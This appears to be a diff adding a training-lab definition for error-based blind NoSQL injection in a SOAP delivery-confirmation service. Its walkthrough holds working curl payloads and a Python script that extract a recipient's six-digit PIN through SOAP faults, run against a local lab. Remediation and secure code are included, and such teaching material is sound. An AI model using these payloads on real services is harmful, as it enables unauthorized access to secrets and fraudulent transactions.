@@ -1,0 +1,164 @@
+# SOAP-07: The delivery PIN. Lab data for the NoSQLi Range academy.
+id: SOAP-07
+order: 38
+title: The delivery PIN
+category: soap-api
+technique: blind
+api: soap
+api_entry: http://127.0.0.1:8680/soap/FulfilmentService (WSDL /soap/FulfilmentService?wsdl)
+difficulty: Advanced
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-203
+summary: ConfirmDelivery compares the PIN inside $expr, and the mapper turns op attributes into expression operators. The answer never
+  changes, but a failing expression becomes a SOAP Fault, so a $cond that fails only when a guess is right reads the PIN.
+scenario: 'Couriers confirm a delivery with ConfirmDelivery and the recipient''s six-digit delivery PIN; the answer is the same whether
+  or not the PIN matches. Swiftship has shipment {pin_tracking} out for delivery to Margaret Ellison-Vance: a high-value parcel. You
+  do not have her PIN.'
+objective: Confirm delivery of shipment {pin_tracking} with its real PIN.
+application:
+  feature: 'Partner fulfilment service: ConfirmDelivery (driver app)'
+  route: POST /soap/FulfilmentService (SOAPAction urn:nexamart2:fulfilment:2019#ConfirmDelivery)
+  vulnerable_parameter: pin, with op and xsi:type attributes and child elements (SOAP Body)
+  other_parameters:
+  - trackingNumber
+  query_context: The PIN is the right-hand side of $eq inside $expr; the answer is constant, a failing expression is a SOAP Fault
+  start: /developers
+query:
+  vulnerable: |-
+    db.shipments.findOne({ trackingNumber: "{pin_tracking}", carrier: "SWIFT", status: "out for delivery",
+      $expr: { $eq: ["$delivery.pin", { $cond: { if: { $in: [{ $substrCP: ["$delivery.pin", 0, 1] }, ["0", "1", "2", "3", "4"]] },
+        then: { $toInt: "$carrier" }, else: false } }] } })   // Fault = yes
+  secure: 'db.shipments.findOne({ trackingNumber: { $eq: "{pin_tracking}" }, carrier: { $eq: "SWIFT" }, status: "out for delivery",
+    "delivery.pin": { $eq: "123456" } })   // pin: six digits'
+learning_objectives:
+- Use SOAP faults as an error-based oracle when the normal answer never changes.
+- Build nested aggregation expressions through an XML mapper (op attributes, item lists, xsi:type).
+prerequisites:
+- BLIND-01 and BOOL-02 help.
+- Python 3 with requests for the extraction script.
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Partner account of Swiftship Couriers, carrier SWIFT (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: Delivery of shipment {pin_tracking} was confirmed with the recipient's PIN.
+  evidence: The shop reports a confirmation only when the PIN text sent equals the stored PIN; the validator compares it with the target
+    shipment.
+reset:
+  procedure: Rebuilds nm2_lab_soap07 with a new random delivery PIN; the shipment is out for delivery again. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/soap.js (region NM2:SOAP-07 secure, confirmDelivery)
+  summary: The PIN must be six digits and is compared with $eq on the stored value; nothing from the request becomes an expression.
+code:
+  region: NM2:SOAP-07
+  vulnerable: services/shop/src/vulnerable/soap07-delivery-pin.js
+  secure: services/shop/src/features/soap.js
+source_to_sink:
+- 'Source: the pin element of ConfirmDelivery (text, attributes and children).'
+- 'Mapper: op="cond" makes {"$cond": …}, <item> children make lists, xsi:type="xsd:int" makes numbers.'
+- 'Sink: db.shipments.findOne({ …, $expr: { $eq: ["$delivery.pin", <pin>] } }).'
+- 'Observed: a SOAP Fault when the expression fails, the same answer otherwise.'
+root_cause: The request builds part of a $expr through a mapper that allows any operator, and database errors are reported to the client
+  as faults, which answers yes-or-no questions about the stored PIN.
+remediation:
+- Accept the PIN only as six digits and compare it with $eq; never place request data in $expr.
+- Report the same answer for errors as for mismatches, and limit confirmation attempts per shipment.
+hints:
+- Find the shipment with FindShipments (status "out for delivery"). Then compare the answers to a normal PIN and to <pin op="ne">x</pin>.
+- The mapper builds $cond, $in and $substrCP from op attributes; children all called item make a list; xsi:type="xsd:int" makes a number.
+- 'Make then fail on the document at run time ({ $toInt: "$carrier" }): a Fault means yes.'
+solution:
+  walkthrough:
+  - text: Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser's developer tools into a shell variable.
+      The partner service reads the lab cookies only; you sign in with the WS-Security UsernameToken in each request.
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'Find the parcel out for delivery:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#FindShipments"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <FindShipments xmlns="urn:nexamart2:fulfilment:2019">
+            <criteria><status>out for delivery</status></criteria>
+          </FindShipments>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Ask "is the first digit 0 to 4?". A Fault (HTTP 500, "The request could not be processed.") means yes, the normal answer
+      means no:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#ConfirmDelivery"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <ConfirmDelivery xmlns="urn:nexamart2:fulfilment:2019">
+            <trackingNumber>{pin_tracking}</trackingNumber>
+            <pin op="cond">
+              <if op="in">
+                <item op="substrCP"><item>$delivery.pin</item><item xsi:type="xsd:int">0</item><item xsi:type="xsd:int">1</item></item>
+                <item><item>0</item><item>1</item><item>2</item><item>3</item><item>4</item></item>
+              </if>
+              <then op="toInt">$carrier</then>
+              <else xsi:type="xsd:boolean">false</else>
+            </pin>
+          </ConfirmDelivery>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Bisect the six digits with a script, then confirm with the PIN:'
+    code: |-
+      import requests
+      URL = "http://127.0.0.1:8680/soap/FulfilmentService"
+      C = "<paste $C>"
+      TN = "{pin_tracking}"
+      ENV = """<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken><wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body><ConfirmDelivery xmlns="urn:nexamart2:fulfilment:2019">
+          <trackingNumber>%s</trackingNumber>%s</ConfirmDelivery></soap:Body>
+      </soap:Envelope>"""
+      H = {"Cookie": C, "Content-Type": "text/xml; charset=utf-8", "SOAPAction": '"urn:nexamart2:fulfilment:2019#ConfirmDelivery"'}
+
+      def fault(pos, digits):  # True when digit `pos` of the PIN is one of `digits`
+          items = "".join("<item>%s</item>" % d for d in digits)
+          pin = ('<pin op="cond"><if op="in"><item op="substrCP"><item>$delivery.pin</item>'
+                 '<item xsi:type="xsd:int">%d</item><item xsi:type="xsd:int">1</item></item><item>%s</item></if>'
+                 '<then op="toInt">$carrier</then><else xsi:type="xsd:boolean">false</else></pin>') % (pos, items)
+          return requests.post(URL, data=ENV % (TN, pin), headers=H).status_code == 500
+
+      code = ""
+      for pos in range(6):
+          c = "0123456789"
+          while len(c) > 1:
+              h = c[:len(c) // 2]
+              c = h if fault(pos, h) else c[len(c) // 2:]
+          code += c
+      print("PIN", code, requests.post(URL, data=ENV % (TN, "<pin>%s</pin>" % code), headers=H).status_code)
+  - text: The last request confirms the delivery and the lab is solved; TrackShipment now shows the parcel delivered. In the secure
+      build a pin with child elements gets the Client fault "pin is required.".
+database_notes: $cond evaluates only the branch it takes, and $toInt of "SWIFT" fails on the document at run time. Four questions settle
+  a digit, so the PIN takes about 24 requests.
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-07-vulnerable]
